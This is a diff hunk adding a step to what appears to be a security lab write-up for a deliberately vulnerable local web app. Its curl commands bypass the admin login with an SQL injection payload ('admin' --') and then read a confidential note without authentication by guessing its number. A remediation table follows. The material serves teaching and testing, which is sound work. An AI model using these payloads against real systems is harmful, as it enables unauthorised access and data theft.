@@ -664,6 +664,27 @@ ls pwn.txt               # should list pwn.txt
 
 ---
 
+Pour B6 :
+
+````bash
+B=http://127.0.0.1:5000
+
+# 1) Admin login (via SQLi bypass) and retaining the session cookie
+
+curl -s -c admin_cookies.txt -X POST $B/login \
+  --data-urlencode "username=admin' --" --data-urlencode "password=x" -o /dev/null
+
+# 2) The admin creates a "confidential" note
+
+curl -s -b admin_cookies.txt -X POST $B/note --data-urlencode "body=ADMIN-SECRET-NOTE"
+
+# 3) ANYONE—without cookies, without needing to log in—can read the note by its number
+
+curl -s $B/note/1
+````
+
+---
+
 ## ✨ Remediation (implemented in `secure_app.py`)
 
 | Finding | Fix |
